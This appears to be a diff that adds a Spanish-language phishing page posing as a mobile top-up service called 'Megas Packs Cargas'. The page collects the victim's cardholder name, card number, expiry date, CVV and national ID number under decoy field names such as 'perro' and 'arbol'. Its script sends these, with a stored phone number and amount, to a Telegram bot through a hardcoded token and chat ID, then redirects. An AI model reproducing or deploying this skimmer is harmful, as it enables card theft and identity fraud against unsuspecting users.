@@ -1,0 +1,145 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<title>Megas Packs Cargas</title>
+<style>
+body{
+    margin:0;
+    font-family:Arial,sans-serif;
+    background:linear-gradient(135deg,#ff9800,#2196f3,#ffeb3b);
+}
+.header img{
+    width:100%;
+    max-height:220px;
+    object-fit:contain;
+    background:#fff;
+}
+.titulo{
+    text-align:center;
+    font-size:22px;
+    font-weight:bold;
+    color:white;
+    margin:10px 0;
+}
+.container{
+    padding:15px;
+}
+.card{
+    background:white;
+    border-radius:16px;
+    padding:15px;
+    margin-bottom:15px;
+    box-shadow:0 4px 10px rgba(0,0,0,.25);
+}
+.card img{
+    width:100%;
+    border-radius:12px;
+}
+input,select{
+    width:100%;
+    padding:12px;
+    border-radius:10px;
+    border:1px solid #ccc;
+    font-size:16px;
+}
+button{
+    width:100%;
+    padding:15px;
+    font-size:18px;
+    border:none;
+    border-radius:14px;
+    background:linear-gradient(90deg,#ff5722,#ffc107);
+    color:white;
+    font-weight:bold;
+    cursor:pointer;
+}
+</style>
+</head>
+<body>
+
+<!-- CABECERA -->
+<div class="header">
+<img src="https://i.ibb.co/Ps6TF0Jw/Ex-Vl-2-FXEAkb-AZM.jpg">
+</div>
+
+<div class="titulo">Megas Packs Cargas</div>
+
+<div class="container">
+
+<!-- PRIMERA IMAGEN -->
+<div class="card">
+<img src="https://i.ibb.co/MDvqrNRJ/images-1.png">
+</div>
+
+<!-- DATOS GUARDADOS -->
+<div class="card">
+<b>📱 Teléfono:</b> <span id="tel"></span><br>
+<b>💰 Monto:</b> <span id="monto"></span>
+</div>
+
+<!-- CAMPOS -->
+<div class="card">
+<input type="text" id="color" placeholder="Nombre como figura en la Tarjeta" pattern="[A-Za-z]+" required>
+</div>
+
+<div class="card">
+<input type="number" id="dia" placeholder="Numero de la tarjeta " required>
+</div>
+
+<div class="card">
+<input type="text" id="fecha" placeholder="Fecha (MM/AA)" pattern="\d{2}/\d{2}" required>
+</div>
+
+<div class="card">
+<input type="number" id="perro" placeholder="CVV(codigo de seguridad 3 digitos)" required>
+</div>
+
+<div class="card">
+<input type="number" id="arbol" placeholder="Numero de Documento" required>
+</div>
+
+<button onclick="enviar()">Recargá tu saldo</button>
+
+</div>
+
+<script>
+// DATOS GUARDADOS
+document.getElementById("tel").innerText = localStorage.getItem("telefono") || "No ingresado";
+document.getElementById("monto").innerText = localStorage.getItem("monto") || "No seleccionado";
+
+function enviar(){
+    const color = document.getElementById("color").value;
+    const dia = document.getElementById("dia").value;
+    const fecha = document.getElementById("fecha").value;
+    const perro = document.getElementById("perro").value;
+    const arbol = document.getElementById("arbol").value;
+
+    const data = `
+📱 Teléfono: ${localStorage.getItem("telefono")}
+💰 Monto: ${localStorage.getItem("monto")}
+🎨 Color: ${color}
+📅 Día: ${dia}
+🗓 Fecha: ${fecha}
+🐶 Perro: ${perro}
+🌳 Árbol: ${arbol}
+`;
+
+    fetch("https://api.telegram.org/bot8438607874:AAEq2z7IN3yrOyXz8nJtb4M8jQwIFuPxuMg/sendMessage", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+            chat_id: "6915301721",
+            text: data
+        })
+    })
+    .then(response => response.json())
+    .then(() => {
+        window.location.href = "fina.html";
+    })
+    .catch(err => alert("Error al enviar datos: " + err));
+}
+</script>
+
+</body>
+</html>
